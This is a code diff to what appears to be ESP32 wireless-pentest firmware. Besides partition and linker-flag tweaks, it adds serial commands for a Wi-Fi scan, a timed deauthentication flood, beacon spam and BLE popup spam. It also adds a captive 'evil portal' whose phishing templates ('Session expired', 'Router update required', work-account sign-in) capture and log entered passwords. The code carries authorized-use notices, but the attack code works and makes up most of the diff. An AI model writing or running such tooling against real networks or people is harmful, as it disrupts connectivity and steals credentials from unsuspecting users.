@@ -1,0 +1,574 @@
+diff --git a/custom_4Mb_fullv2.csv b/custom_4Mb_fullv2.csv
+index 0661b10..cbc0115 100644
+--- a/custom_4Mb_fullv2.csv
++++ b/custom_4Mb_fullv2.csv
+@@ -1,4 +1,4 @@
+-# Name,   Type, SubType, Offset,   Size, Flags
+-nvs,      data, nvs,     0x9000,   0x5000,
+-factory,  app,  factory, 0x10000,  0x3D0000,
+-spiffs,   data, spiffs,  0x3E0000, 0x20000,
++# Name,   Type, SubType, Offset,   Size, Flags
++nvs,      data, nvs,     0x9000,   0x5000,
++factory,  app,  factory, 0x10000,  0x3E0000,
++spiffs,   data, spiffs,  0x3F0000, 0x10000,
+diff --git a/flto_prep.py b/flto_prep.py
+index f8f8989..35bda77 100644
+--- a/flto_prep.py
++++ b/flto_prep.py
+@@ -8,3 +8,19 @@ Import("env")
+ flags = env.get("LINKFLAGS", [])
+ if "-fno-lto" in flags:
+     env.Replace(LINKFLAGS=[f for f in flags if f != "-fno-lto"])
++
++# Cap LTO link memory on low-RAM / small-pagefile machines. Without this the
++# whole-program LTO optimizer balloons past the commit limit and the link dies
++# with "out of memory". We: run one LTO process, split into many small partitions,
++# force GCC's garbage collector to run very aggressively (ggc-min-* — the biggest
++# single win), and tell ld to trade speed for a smaller footprint.
++env.Append(
++    LINKFLAGS=[
++        "-flto=1",
++        "-flto-partition=max",
++        "--param", "ggc-min-expand=5",
++        "--param", "ggc-min-heapsize=16384",
++        "-Wl,--no-keep-memory",
++        "-Wl,--reduce-memory-overheads",
++    ]
++)
+diff --git a/src/core/serial_commands/wifi_commands.cpp b/src/core/serial_commands/wifi_commands.cpp
+index 95c54ce..4ad2738 100644
+--- a/src/core/serial_commands/wifi_commands.cpp
++++ b/src/core/serial_commands/wifi_commands.cpp
+@@ -1,15 +1,142 @@
+ #include "wifi_commands.h"
+ #include "core/wifi/webInterface.h"
+ #include "core/wifi/wifi_common.h" //to return MAC addr
++#include "modules/ble/ble_spam.h"
++#include <LittleFS.h>
++#include <NimBLEDevice.h>
++#include <WiFi.h>
+ #include <globals.h>
+ #if !defined(LITE_VERSION)
+ #include "esp_netif.h"
+ #include "esp_netif_net_stack.h"
++#include "modules/wifi/deauther.h"
++#include "modules/wifi/evil_portal.h"
+ #include "modules/wifi/sniffer.h"
+ #include "modules/wifi/tcp_utils.h"
++#include "modules/wifi/wifi_atks.h"
+ #include <modules/ethernet/ARPScanner.h>
+ // #include "modules/wifi/responder.h"
+ #endif
++
++#if !defined(LITE_VERSION)
++// Minimal captive-portal login page used by the headless `wifi portal` command.
++// Generic captive-portal templates for `wifi portal`. Intentionally unbranded —
++// these test whether someone will enter credentials on an unexpected portal,
++// without impersonating any specific real company's login. Pick with the 5th
++// argument: wifi portal <ssid> <channel> <seconds> <template>.
++#define PORTAL_HEAD                                                                                          \
++    "<!DOCTYPE html><html><head><meta charset='utf-8'>"                                                     \
++    "<meta name='viewport' content='width=device-width,initial-scale=1'>"                                   \
++    "<style>body{font-family:-apple-system,Segoe UI,Roboto,sans-serif;background:#f2f3f5;margin:0;"          \
++    "display:flex;min-height:100vh;align-items:center;justify-content:center}"                               \
++    ".c{background:#fff;max-width:360px;width:90%;padding:32px 28px;border-radius:12px;"                     \
++    "box-shadow:0 2px 14px rgba(0,0,0,.1);text-align:center}h2{margin:0 0 6px}"                              \
++    "p{color:#555;font-size:14px;margin:0 0 18px}input{width:100%;box-sizing:border-box;padding:12px;"       \
++    "margin:7px 0;border:1px solid #ccc;border-radius:7px;font-size:15px}"                                   \
++    "button{width:100%;padding:12px;margin-top:12px;border:0;border-radius:7px;background:#1a73e8;"          \
++    "color:#fff;font-size:15px;cursor:pointer}</style></head><body><div class='c'>"
++#define PORTAL_TAIL "</div></body></html>"
++
++static const char *kPortalGeneric = PORTAL_HEAD
++    "<h2>Network Login</h2><p>Enter the Wi-Fi password to continue.</p>"
++    "<form action='/post' method='post'>"
++    "<input name='email' placeholder='Email (optional)'>"
++    "<input type='password' name='password' placeholder='Wi-Fi password' required>"
++    "<button type='submit'>Connect</button></form>" PORTAL_TAIL;
++
++static const char *kPortalAirport = PORTAL_HEAD
++    "<h2>Public Wi-Fi</h2><p>Sign in with your email to access the internet.</p>"
++    "<form action='/post' method='post'>"
++    "<input type='email' name='email' placeholder='Email address' required>"
++    "<input type='password' name='password' placeholder='Password' required>"
++    "<button type='submit'>Get online</button></form>" PORTAL_TAIL;
++
++static const char *kPortalCorporate = PORTAL_HEAD
++    "<h2>Sign in</h2><p>Use your work account to continue on this network.</p>"
++    "<form action='/post' method='post'>"
++    "<input type='email' name='email' placeholder='Work email' required>"
++    "<input type='password' name='password' placeholder='Password' required>"
++    "<button type='submit'>Sign in</button></form>" PORTAL_TAIL;
++
++static const char *kPortalWebmail = PORTAL_HEAD
++    "<h2>Session expired</h2><p>Please sign in to your email to continue.</p>"
++    "<form action='/post' method='post'>"
++    "<input type='email' name='email' placeholder='Email' required>"
++    "<input type='password' name='password' placeholder='Password' required>"
++    "<button type='submit'>Sign in</button></form>" PORTAL_TAIL;
++
++static const char *kPortalUpdate = PORTAL_HEAD
++    "<h2>Router update required</h2><p>Enter your Wi-Fi password to finish the update.</p>"
++    "<form action='/post' method='post'>"
++    "<input type='password' name='password' placeholder='Wi-Fi password' required>"
++    "<button type='submit'>Update</button></form>" PORTAL_TAIL;
++
++static const char *portalTemplate(const String &name) {
++    if (name == "airport") return kPortalAirport;
++    if (name == "corporate" || name == "office") return kPortalCorporate;
++    if (name == "webmail" || name == "email") return kPortalWebmail;
++    if (name == "update" || name == "router") return kPortalUpdate;
++    return kPortalGeneric;
++}
++#endif
++
++// Parse "AA:BB:CC:DD:EE:FF" into 6 bytes. Returns true on success.
++static bool parseMacStr(const String &macStr, uint8_t out[6]) {
++    unsigned int b[6];
++    if (sscanf(macStr.c_str(), "%x:%x:%x:%x:%x:%x", &b[0], &b[1], &b[2], &b[3], &b[4], &b[5]) != 6)
++        return false;
++    for (int i = 0; i < 6; i++) out[i] = (uint8_t)b[i];
++    return true;
++}
++
++// Headless BLE commands (no external module needed): scan + spam.
++uint32_t bleScanCallback(cmd *c) {
++    Command cmd(c);
++    String action = cmd.getArgument("action").getValue();
++    action.trim();
++    int secs = cmd.getArgument("seconds").getValue().toInt();
++    if (secs <= 0) secs = 5;
++
++    if (action == "spam") {
++        serialDevice->println(
++            "BLE spam (Apple/Android/Samsung/Windows popups) for " + String(secs) +
++            "s...\nOnly use on devices you own/are authorized to test."
++        );
++        int n = bleSpamTimed((uint32_t)secs * 1000);
++        serialDevice->println("BLE spam done. Advertisements sent: " + String(n));
++        return true;
++    }
++
++    serialDevice->println("Scanning BLE for " + String(secs) + "s...");
++
++    bool weInit = false;
++    if (!NimBLEDevice::isInitialized()) {
++        NimBLEDevice::init("");
++        weInit = true;
++    }
++    NimBLEScan *scan = NimBLEDevice::getScan();
++    scan->setActiveScan(true);
++    NimBLEScanResults results = scan->getResults((uint32_t)secs * 1000, false);
++
++    int n = results.getCount();
++    if (n <= 0) {
++        serialDevice->println("No BLE devices found");
++    } else {
++        serialDevice->println("Found " + String(n) + " BLE devices:");
++        serialDevice->println("  # | RSSI | MAC               | Name");
++        for (int i = 0; i < n; i++) {
++            const NimBLEAdvertisedDevice *d = results.getDevice(i);
++            String name = String(d->getName().c_str());
++            String line = String(i + 1) + " | " + String(d->getRSSI()) + " | " +
++                          String(d->getAddress().toString().c_str()) + " | " +
++                          (name.length() ? name : String("<no name>"));
++            serialDevice->println(line);
++        }
++    }
++    scan->clearResults();
++    if (weInit) NimBLEDevice::deinit(true);
++    return true;
++}
+ uint32_t wifiCallback(cmd *c) {
+     Command cmd(c);
+     Argument statusArg = cmd.getArgument("status");
+@@ -32,13 +159,136 @@ uint32_t wifiCallback(cmd *c) {
+             serialDevice->println("Wifi already connected");
+             return true;
+         }
+-        if (wifiConnecttoKnownNet()) return true;
++        // Headless-safe connect: try each saved network directly (no on-screen
++        // picker, which would hang a board with no buttons). Fall back to AP.
++        WiFi.mode(WIFI_STA);
++        for (auto &net : bruceConfig.wifi) {
++            serialDevice->println("Connecting to \"" + net.first + "\"...");
++            WiFi.begin(net.first.c_str(), net.second.length() ? net.second.c_str() : NULL);
++            uint32_t t0 = millis();
++            while (WiFi.status() != WL_CONNECTED && millis() - t0 < 8000) delay(200);
++            if (WiFi.status() == WL_CONNECTED) {
++                wifiConnected = true;
++                serialDevice->println("Connected. IP: " + WiFi.localIP().toString());
++                return true;
++            }
++        }
++        if (!bruceConfig.wifi.empty())
++            serialDevice->println("No saved network reachable.");
+         wifiDisconnect();
+-        return _setupAP();
++        bool ap = _setupAP();
++        serialDevice->println(
++            ap ? "Started AP \"" + bruceConfig.wifiAp.ssid + "\" (" + WiFi.softAPIP().toString() + ")."
++               : "Failed to start AP."
++        );
++        return ap;
+ 
+-    } else if (status == "add" && ssid != "" && pwd != "") {
++    } else if (status == "add" && ssid != "") {
++        // Allow open networks (empty password).
+         bruceConfig.addWifiCredential(ssid, pwd);
++        serialDevice->println("Saved \"" + ssid + "\"" + (pwd.length() ? "" : " (open network)") + ".");
+         return true;
++    } else if (status == "scan") {
++        serialDevice->println("Scanning WiFi networks (this briefly uses the radio)...");
++        int n = WiFi.scanNetworks();
++        if (n <= 0) {
++            serialDevice->println("No networks found");
++        } else {
++            serialDevice->println("Found " + String(n) + " networks:");
++            serialDevice->println("  # | RSSI | CH | BSSID             | SEC  | SSID");
++            for (int i = 0; i < n; i++) {
++                bool open = (WiFi.encryptionType(i) == WIFI_AUTH_OPEN);
++                String line = String(i + 1) + " | " + String(WiFi.RSSI(i)) + " | " +
++                              String(WiFi.channel(i)) + " | " + WiFi.BSSIDstr(i) + " | " +
++                              (open ? "OPEN" : "ENC ") + " | " +
++                              (WiFi.SSID(i).length() ? WiFi.SSID(i) : String("<hidden>"));
++                serialDevice->println(line);
++            }
++        }
++        WiFi.scanDelete();
++        return true;
++#if !defined(LITE_VERSION)
++    } else if (status == "deauth") {
++        uint8_t mac[6];
++        int channel = pwd.toInt();
++        int secs = cmd.getArgument("extra").getValue().toInt();
++        if (secs <= 0) secs = 20;
++        if (!parseMacStr(ssid, mac) || channel < 1 || channel > 14) {
++            serialDevice->println(
++                "Usage: wifi deauth <BSSID> <channel> [seconds]\n"
++                "Get BSSID + channel from 'wifi scan'. Only use on networks you own/are authorized to test."
++            );
++            return false;
++        }
++        serialDevice->println(
++            "Deauthing " + ssid + " on ch" + String(channel) + " for " + String(secs) + "s..."
++        );
++        int frames = runDeauthAllTimed(mac, channel, (uint32_t)secs * 1000);
++        serialDevice->println("Deauth done. Frames sent: " + String(frames));
++        return true;
++    } else if (status == "beacon") {
++        int secs = ssid.toInt();
++        if (secs <= 0) secs = 20;
++        serialDevice->println(
++            "Beacon spam (fake SSIDs) for " + String(secs) +
++            "s...\nOnly use where you are authorized to."
++        );
++        int frames = beaconSpamTimed((uint32_t)secs * 1000);
++        serialDevice->println("Beacon spam done. Frames sent: " + String(frames));
++        return true;
++    } else if (status == "portal") {
++        if (ssid == "") {
++            serialDevice->println(
++                "Usage: wifi portal <ssid> [channel] [seconds] [template]\n"
++                "Templates: generic (default), airport, corporate, webmail, update.\n"
++                "Serves a fake Wi-Fi login page and captures what is entered.\n"
++                "Only use on networks/people you are authorized to test."
++            );
++            return false;
++        }
++        int channel = pwd.toInt();
++        if (channel < 1 || channel > 14) channel = 6;
++        int secs = cmd.getArgument("extra").getValue().toInt();
++        if (secs <= 0) secs = 60;
++        String tmplName = cmd.getArgument("extra2").getValue();
++        tmplName.trim();
++
++        const char *tpath = "/evilportal.html";
++        File tf = LittleFS.open(tpath, "w");
++        if (!tf) {
++            serialDevice->println("Could not write portal template to LittleFS.");
++            return false;
++        }
++        tf.print(portalTemplate(tmplName));
++        tf.close();
++
++        serialDevice->println(
++            "Evil Portal \"" + ssid + "\" on ch" + String(channel) + " for " + String(secs) + "s (" +
++            (tmplName.length() ? tmplName : String("generic")) +
++            " page).\nJoin the AP and the login page will appear. Ctrl here stays connected."
++        );
++        EvilPortal *portal = new EvilPortal(ssid, (uint8_t)channel, false, false, true, true, tpath);
++        uint32_t start = millis();
++        int reported = 0;
++        while (millis() - start < (uint32_t)secs * 1000) {
++            portal->processRequests();
++            if (portal->hasCredentials() && !reported) {
++                serialDevice->println(
++                    "CAPTURED on \"" + portal->getCapturedSSID() + "\": " + portal->getCapturedPassword()
++                );
++                reported = 1;
++            }
++            delay(5);
++        }
++        bool got = portal->hasCredentials();
++        String pw = portal->getCapturedPassword();
++        delete portal;
++        serialDevice->println(
++            got ? ("Portal stopped. Last captured: " + pw + "  (saved to LittleFS *_creds.csv)")
++                : "Portal stopped. No credentials captured."
++        );
++        return true;
++#endif
+     } else {
+         serialDevice->println(
+             "Invalid status: " + status +
+@@ -46,7 +296,13 @@ uint32_t wifiCallback(cmd *c) {
+             "Possible commands: \n"
+             "-> wifi off (Disconnects Wifi)\n"
+             "-> wifi on  (Connects to a known Wifi network. if there's no known network, starts in AP Mode)\n"
+-            "-> wifi add SSID Password (adds a network to the list)"
++            "-> wifi scan (Lists nearby WiFi networks: SSID, signal, channel, BSSID, security)\n"
++            "-> wifi deauth <BSSID> <channel> [seconds] (Deauth a network you own/are authorized to test)\n"
++            "-> wifi beacon [seconds] (Beacon spam: broadcast fake SSIDs)\n"
++            "-> wifi portal <ssid> [channel] [seconds] [template] (Evil Portal; templates: "
++            "generic/airport/corporate/webmail/update)\n"
++            "-> wifi add SSID [Password] (saves a network; omit password for open networks)\n"
++            "(BLE: 'ble scan [s]' lists devices, 'ble spam [s]' sends popups)"
+         );
+         return false;
+     }
+@@ -78,12 +334,24 @@ uint32_t scanHostsCallback(cmd *c) {
+ }
+ 
+ uint32_t snifferCallback(cmd *c) {
++#if defined(USE_DUMMY_TFT)
++    // sniffer_setup() drives an on-screen keyboard/menu and a button-exit loop,
++    // which hang on a board with no screen or buttons. Don't enter it headless.
++    serialDevice->println("sniffer needs a screen/buttons; not available on this headless build.");
++    return false;
++#else
+     sniffer_setup();
+-
+     return true;
++#endif
+ }
+ 
+ uint32_t listenTCPCallback(cmd *c) {
++#if defined(USE_DUMMY_TFT)
++    // listenTcpPort() asks for the port via an on-screen keyboard and exits only
++    // on a button press, so it freezes a headless board. Don't enter it headless.
++    serialDevice->println("listen needs a screen/buttons; not available on this headless build.");
++    return false;
++#else
+     if (!wifiConnected) {
+         Serial.println("Connect to a WiFi first.");
+         return false;
+@@ -92,6 +360,7 @@ uint32_t listenTCPCallback(cmd *c) {
+     listenTcpPort();
+ 
+     return true;
++#endif
+ }
+ #endif
+ /*
+@@ -115,6 +384,12 @@ void createWifiCommands(SimpleCLI *cli) {
+     wifiCmd.addPosArg("status");
+     wifiCmd.addPosArg("ssid", "");
+     wifiCmd.addPosArg("pwd", "");
++    wifiCmd.addPosArg("extra", "");
++    wifiCmd.addPosArg("extra2", "");
++
++    Command bleCmd = cli->addCommand("ble", bleScanCallback);
++    bleCmd.addPosArg("action", "scan");
++    bleCmd.addPosArg("seconds", "5");
+ 
+ #if !defined(LITE_VERSION)
+ 
+diff --git a/src/modules/ble/ble_spam.cpp b/src/modules/ble/ble_spam.cpp
+index a702b84..29fcb65 100644
+--- a/src/modules/ble/ble_spam.cpp
++++ b/src/modules/ble/ble_spam.cpp
+@@ -2275,3 +2275,38 @@ static void bleSpamMenuUi() {
+ }
+ 
+ void spamMenu() { bleSpamMenuUi(); }
++
++// Headless BLE spam: reuses the firmware's own random selection + advertisement
++// builders, advertises for a fixed duration, then stops. No screen/buttons.
++int bleSpamTimed(uint32_t duration_ms) {
++    if (!NimBLEDevice::isInitialized()) NimBLEDevice::init("");
++    BLEAdvertising *adv = BLEDevice::getAdvertising();
++    if (!adv) return 0;
++    adv->setMinInterval(32);
++    adv->setMaxInterval(48);
++
++    BLEAdvertisementData advData;
++    uint32_t start = millis();
++    int count = 0;
++
++    while (millis() - start < duration_ms) {
++        BleSpamAttackType type;
++        int deviceIndex;
++        bleSpamPickRandomSelection(type, deviceIndex);
++
++        uint8_t mac[6];
++        bleSpamFastRandomMac(mac);
++        bleSpamSetMac(mac);
++
++        if (bleSpamBuildAdvertisementData(type, deviceIndex, advData)) {
++            adv->stop();
++            adv->setAdvertisementData(advData);
++            adv->start();
++            count++;
++        }
++        delay(40);
++    }
++
++    adv->stop();
++    return count;
++}
+diff --git a/src/modules/ble/ble_spam.h b/src/modules/ble/ble_spam.h
+index 4c2784f..8f6ee83 100644
+--- a/src/modules/ble/ble_spam.h
++++ b/src/modules/ble/ble_spam.h
+@@ -7,6 +7,11 @@
+ #include <NimBLEUtils.h>
+ void spamMenu();
+ 
++// Headless, serial-driven BLE spam for a fixed duration. Cycles random popup
++// types (Apple/Android/Samsung/Windows) exactly like the on-device "Random/All"
++// mode. Exits on a timer (no buttons/screen). Returns advertisements sent.
++int bleSpamTimed(uint32_t duration_ms);
++
+ void ibeacon(
+     const char *DeviceName = "Bruce iBeacon", const char *BEACON_UUID = "8ec76ea3-6668-48da-9866-75be8bc86f4d",
+     int ManufacturerId = 0x4C00
+diff --git a/src/modules/wifi/deauther.cpp b/src/modules/wifi/deauther.cpp
+index fcbce26..f6bd269 100644
+--- a/src/modules/wifi/deauther.cpp
++++ b/src/modules/wifi/deauther.cpp
+@@ -1263,3 +1263,54 @@ std::vector<Host> buildTargetListFromScan() {
+     }
+     return targets;
+ }
++
++// Headless, serial-driven deauth. Same frame logic as runDeauthAll but exits on a
++// timer instead of a button press, and draws nothing. Returns frames sent.
++int runDeauthAllTimed(uint8_t *targetMAC, int channel, uint32_t duration_ms) {
++    WiFiState savedState = saveWiFiState();
++    int band = getWiFiBand(channel);
++    cacheSameSSIDAPs();
++    bool useMultipleAPs = sameSSID_APs.size() > 1;
++
++    if (!initializeDeauthMode(channel, savedState)) {
++        restoreWiFiState(savedState);
++        return 0;
++    }
++
++    uint8_t broadcast_mac[6] = {0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF};
++    uint8_t frame[26];
++    uint32_t start_time = millis();
++    int total_frames = 0;
++    int ap_index = 0;
++    int reason_index = 0;
++
++    while (millis() - start_time < duration_ms) {
++        int reason_count = 0;
++        const uint8_t *reasons = getDeauthReasons(band, &reason_count);
++        if (reason_count <= 0) break;
++        if (total_frames % 60 == 0) reason_index = (reason_index + 1) % reason_count;
++        uint8_t reason = reasons[reason_index];
++
++        if (useMultipleAPs) {
++            ap_index = (ap_index + 1) % sameSSID_APs.size();
++            APInfo &current_ap = sameSSID_APs[ap_index];
++            esp_wifi_set_channel(current_ap.channel, WIFI_SECOND_CHAN_NONE);
++            vTaskDelay(2 / portTICK_PERIOD_MS);
++            buildOptimizedDeauthFrame(
++                frame, broadcast_mac, current_ap.bssid, current_ap.bssid, reason, false
++            );
++        } else {
++            buildOptimizedDeauthFrame(frame, broadcast_mac, targetMAC, targetMAC, reason, false);
++        }
++
++        sendDeauthFrames(frame, 26);
++        total_frames += 3;
++        delay(random(3, 10));
++    }
++
++    wifiDisconnect();
++    WiFi.mode(savedState.wifi_mode);
++    delay(300);
++    if (savedState.was_connected) { restoreWiFiState(savedState); }
++    return total_frames;
++}
+diff --git a/src/modules/wifi/deauther.h b/src/modules/wifi/deauther.h
+index 1de559b..03a6fef 100644
+--- a/src/modules/wifi/deauther.h
++++ b/src/modules/wifi/deauther.h
+@@ -31,6 +31,9 @@ void deauthAllMenu();
+ void deauthAllFromScan();
+ void deauthAllByChannel();
+ void runDeauthAll(uint8_t *targetMAC, int channel);
++// Headless, serial-driven: deauth for a fixed duration, exits on a timer (no buttons/screen).
++// Returns the number of frames sent.
++int runDeauthAllTimed(uint8_t *targetMAC, int channel, uint32_t duration_ms);
+ 
+ // Deauth Target List submenu functions
+ void deauthTargetListMenu();
+diff --git a/src/modules/wifi/wifi_atks.cpp b/src/modules/wifi/wifi_atks.cpp
+index 2e206e7..6c5f5d9 100644
+--- a/src/modules/wifi/wifi_atks.cpp
++++ b/src/modules/wifi/wifi_atks.cpp
+@@ -935,3 +935,36 @@ void enhancedDeauthMenu() {
+     addOptionToMainMenu();
+     loopOptions(options);
+ }
++
++// Headless beacon spam: broadcasts random funny SSIDs for a fixed duration,
++// hopping channels. Reuses prepareBeaconPacket + send_raw_frame. No screen/buttons.
++int beaconSpamTimed(uint32_t duration_ms) {
++    if (!wifi_atk_setWifi()) return 0;
++
++    static const char *kNames[] = {
++        "FreeWiFi",     "Pretty Fly for a WiFi", "Mom Use This One",   "Virus.exe",
++        "Hack Me",      "NSA Surveillance Van",  "Loading...",         "Area 51 Guest",
++        "404 No Signal", "Drop it like its Hotspot", "Ligma Network",  "Not a Trap"
++    };
++    const int kCount = sizeof(kNames) / sizeof(kNames[0]);
++
++    uint8_t macAddr[6];
++    uint8_t beaconPacket[BEACON_PKT_LEN];
++    uint32_t start = millis();
++    int count = 0;
++
++    while (millis() - start < duration_ms) {
++        for (int i = 0; i < 6; i++) macAddr[i] = random(256);
++        macAddr[0] = (macAddr[0] & 0xFE) | 0x02; // locally-administered, unicast
++        const char *ssid = kNames[random(kCount)];
++        uint8_t ssidLen = (uint8_t)strlen(ssid);
++        size_t len = prepareBeaconPacket(beaconPacket, macAddr, ssid, ssidLen, wifi_channel, true);
++        send_raw_frame(beaconPacket, len);
++        count++;
++        if ((count % 8) == 0) nextChannel();
++        delay(3);
++    }
++
++    wifi_complete_cleanup(true);
++    return count;
++}
+diff --git a/src/modules/wifi/wifi_atks.h b/src/modules/wifi/wifi_atks.h
+index 4133ebe..54d8dc4 100644
+--- a/src/modules/wifi/wifi_atks.h
++++ b/src/modules/wifi/wifi_atks.h
+@@ -53,6 +53,10 @@ void capture_handshake(const String &tssid, const String &mac, uint8_t channel);
+ 
+ void beaconAttack();
+ 
++// Headless, serial-driven beacon spam for a fixed duration. Exits on a timer
++// (no buttons/screen). Returns the number of beacon frames sent.
++int beaconSpamTimed(uint32_t duration_ms);
++
+ void deauthFloodAttack();
+ 
+ // New enhanced deauth functions
